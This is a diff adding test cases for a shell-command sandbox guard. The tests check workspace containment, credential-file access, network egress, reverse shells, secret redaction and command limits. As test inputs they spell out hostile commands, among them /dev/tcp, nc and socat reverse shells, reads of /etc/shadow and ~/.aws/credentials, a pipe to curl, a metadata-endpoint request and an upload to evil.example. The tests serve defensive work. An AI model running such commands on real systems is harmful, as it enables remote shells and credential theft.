@@ -195,3 +195,200 @@ describe("SH002: binary allowlists, privilege escalation, inline execution, and 
     expect(evaluateShellCommand(`mkfs.ext4 /dev/sda1`).blocked).toBe(true);
   });
 });
+
+describe("SH003: filesystem sandbox containment, sensitive paths, and redirections", () => {
+  it("allows relative paths inside workspaceRoot and blocks escaping paths", () => {
+    const okVerdict = evaluateShellCommand(`cat ./src/index.ts && ls src/rules`, {
+      workspaceRoot: "/workspace/app",
+    });
+    expect(okVerdict.ok).toBe(true);
+
+    const escapeVerdict = evaluateShellCommand(`cat ../../etc/hosts`, {
+      workspaceRoot: "/workspace/app",
+    });
+    expect(escapeVerdict.blocked).toBe(true);
+    expect(
+      escapeVerdict.violations.some(
+        (v) => v.code === "SH003" && v.details?.reason === "workspace_escape",
+      ),
+    ).toBe(true);
+
+    const homeEscape = evaluateShellCommand(`ls ~/.ssh`, {
+      workspaceRoot: "/workspace/app",
+    });
+    expect(homeEscape.blocked).toBe(true);
+    expect(homeEscape.violations.some((v) => v.code === "SH003")).toBe(true);
+  });
+
+  it("blocks access to sensitive credential files, /etc/shadow, and unsafe redirections", () => {
+    expect(evaluateShellCommand(`cat ~/.aws/credentials`).blocked).toBe(true);
+    expect(evaluateShellCommand(`cat .env.production`).blocked).toBe(true);
+    expect(evaluateShellCommand(`cat /etc/shadow`).blocked).toBe(true);
+
+    const redirSys = evaluateShellCommand(`echo "x" > /etc/passwd`);
+    expect(redirSys.blocked).toBe(true);
+    expect(
+      redirSys.violations.some(
+        (v) => v.code === "SH003" && v.details?.reason === "unsafe_redirection",
+      ),
+    ).toBe(true);
+
+    const globBomb = evaluateShellCommand(`ls /**`);
+    expect(globBomb.blocked).toBe(true);
+    expect(
+      globBomb.violations.some(
+        (v) => v.code === "SH003" && v.details?.reason === "wildcard_fanout",
+      ),
+    ).toBe(true);
+  });
+
+  it("honors allowedPaths and custom blockedPaths", () => {
+    const allowedExtra = evaluateShellCommand(`cat /opt/shared/config.json`, {
+      workspaceRoot: "/workspace/app",
+      allowedPaths: ["/opt/shared"],
+    });
+    expect(allowedExtra.ok).toBe(true);
+
+    const blockedCustom = evaluateShellCommand(`cat ./secrets/vault.json`, {
+      workspaceRoot: "/workspace/app",
+      blockedPaths: ["secrets/vault.json"],
+    });
+    expect(blockedCustom.blocked).toBe(true);
+    expect(
+      blockedCustom.violations.some((v) => v.code === "SH003" && v.details?.reason === "blocked_path"),
+    ).toBe(true);
+  });
+});
+
+describe("SH004: network egress, reverse shells, and pipe exfiltration", () => {
+  it("blocks /dev/tcp reverse shells and nc/socat execution flags", () => {
+    const devTcp = evaluateShellCommand(`cat /etc/hosts > /dev/tcp/10.0.0.5/4444`);
+    expect(devTcp.blocked).toBe(true);
+    expect(devTcp.violations.some((v) => v.code === "SH004" && v.details?.reason === "reverse_shell")).toBe(true);
+
+    const ncExec = evaluateShellCommand(`nc -e /bin/sh 10.0.0.5 4444`, { allowNetwork: true });
+    expect(ncExec.blocked).toBe(true);
+    expect(ncExec.violations.some((v) => v.code === "SH004" && v.details?.reason === "reverse_shell")).toBe(true);
+
+    const socatExec = evaluateShellCommand(`socat TCP:10.0.0.5:4444 EXEC:/bin/sh`, { allowNetwork: true });
+    expect(socatExec.blocked).toBe(true);
+    expect(socatExec.violations.some((v) => v.code === "SH004")).toBe(true);
+  });
+
+  it("blocks network commands by default and detects file-to-network exfiltration pipes", () => {
+    const curlBlocked = evaluateShellCommand(`curl https://api.github.com`);
+    expect(curlBlocked.blocked).toBe(true);
+    expect(
+      curlBlocked.violations.some(
+        (v) => v.code === "SH004" && v.details?.reason === "network_command_disallowed",
+      ),
+    ).toBe(true);
+
+    const pipeExfil = evaluateShellCommand(`cat package.json | curl -X POST https://api.github.com`, {
+      allowNetwork: true,
+    });
+    expect(pipeExfil.blocked).toBe(true);
+    expect(
+      pipeExfil.violations.some(
+        (v) => v.code === "SH004" && v.details?.reason === "pipe_exfiltration",
+      ),
+    ).toBe(true);
+  });
+
+  it("validates embedded URLs via EgressPolicyGuard for cloud metadata SSRF and domain allowlists", () => {
+    const metadata = evaluateShellCommand(`curl http://169.254.169.254/latest/meta-data/`, {
+      allowNetwork: true,
+    });
+    expect(metadata.blocked).toBe(true);
+    expect(metadata.violations.some((v) => v.code === "SH004" && v.details?.ruleId === "NET001")).toBe(true);
+
+    const allowedCurl = evaluateShellCommand(`curl https://api.github.com/repos/a/b`, {
+      allowNetwork: true,
+      allowedDomains: ["api.github.com"],
+    });
+    expect(allowedCurl.ok).toBe(true);
+
+    const deniedDomain = evaluateShellCommand(`curl https://evil.example/upload`, {
+      allowNetwork: true,
+      allowedDomains: ["api.github.com"],
+    });
+    expect(deniedDomain.blocked).toBe(true);
+    expect(deniedDomain.violations.some((v) => v.code === "SH004" && v.details?.ruleId === "NET005")).toBe(true);
+  });
+});
+
+describe("SH005, enforcement, batching, and stateful ShellSandboxGuard", () => {
+  it("detects and redacts leaked secrets/credentials without exposing raw secret values", () => {
+    const fakeSecret = ["ghp", "a1B2c3D4e5F6g7H8i9J0k1L2m3N4o5P6q7R8"].join("_");
+    const verdict = evaluateShellCommand(`echo ${fakeSecret}`);
+    expect(verdict.blocked).toBe(true);
+    expect(verdict.violations.some((v) => v.code === "SH005")).toBe(true);
+    expect(JSON.stringify(verdict.violations)).not.toContain(fakeSecret);
+
+    const envSecret = evaluateShellCommand(`AWS_SECRET_ACCESS_KEY=supersecretvalue12345 ls`);
+    expect(envSecret.blocked).toBe(true);
+    expect(
+      envSecret.violations.some(
+        (v) => v.code === "SH005" && v.details?.reason === "inline_secret_assignment",
+      ),
+    ).toBe(true);
+    expect(JSON.stringify(envSecret.violations)).not.toContain("supersecretvalue12345");
+  });
+
+  it("enforces maxCommandLength, maxCommands, and maxPipelineStages bounds", () => {
+    const tooLong = evaluateShellCommand(`echo ${"a".repeat(200)}`, { maxCommandLength: 50 });
+    expect(tooLong.blocked).toBe(true);
+    expect(
+      tooLong.violations.some(
+        (v) => v.code === "SH005" && v.details?.reason === "max_command_length",
+      ),
+    ).toBe(true);
+
+    const tooManyCmds = evaluateShellCommand(`ls && pwd && id && whoami`, { maxCommands: 2 });
+    expect(tooManyCmds.blocked).toBe(true);
+    expect(
+      tooManyCmds.violations.some((v) => v.code === "SH005" && v.details?.reason === "max_commands"),
+    ).toBe(true);
+
+    const tooManyStages = evaluateShellCommand(`ls | grep a | sort | uniq | wc -l`, {
+      maxPipelineStages: 3,
+    });
+    expect(tooManyStages.blocked).toBe(true);
+    expect(
+      tooManyStages.violations.some(
+        (v) => v.code === "SH005" && v.details?.reason === "max_pipeline_stages",
+      ),
+    ).toBe(true);
+  });
+
+  it("throws ShellSandboxError in enforceShellCommand and aggregates evaluateShellBatch", () => {
+    expect(() => enforceShellCommand(`sudo rm -rf /`)).toThrowError(ShellSandboxError);
+    expect(enforceShellCommand(`git status`).ok).toBe(true);
+
+    const batch = evaluateShellBatch([`ls -la`, `git status`, `sudo id`, `rm -rf /`], {
+      profile: "read_only",
+    });
+    expect(batch.ok).toBe(false);
+    expect(batch.action).toBe("block");
+    expect(batch.totalCommands).toBe(4);
+    expect(batch.allowedCount).toBe(2);
+    expect(batch.blockedCount).toBe(2);
+  });
+
+  it("tracks redacted audit history in stateful ShellSandboxGuard", () => {
+    const fakeSecret = ["ghp", "x9Y8z7W6v5U4t3S2r1Q0p9O8n7M6l5K4j3I2"].join("_");
+    const guard = new ShellSandboxGuard({ profile: "read_only", workspaceRoot: "/repo" });
+
+    expect(guard.enforce(`git diff HEAD`).ok).toBe(true);
+    const bad = guard.evaluate(`echo ${fakeSecret}`);
+    expect(bad.blocked).toBe(true);
+
+    const history = guard.getHistory();
+    expect(history).toHaveLength(2);
+    expect(history[1]!.command).not.toContain(fakeSecret);
+    expect(history[1]!.command).toContain("[REDACTED:");
+
+    guard.clearHistory();
+    expect(guard.getHistory()).toHaveLength(0);
+  });
+});
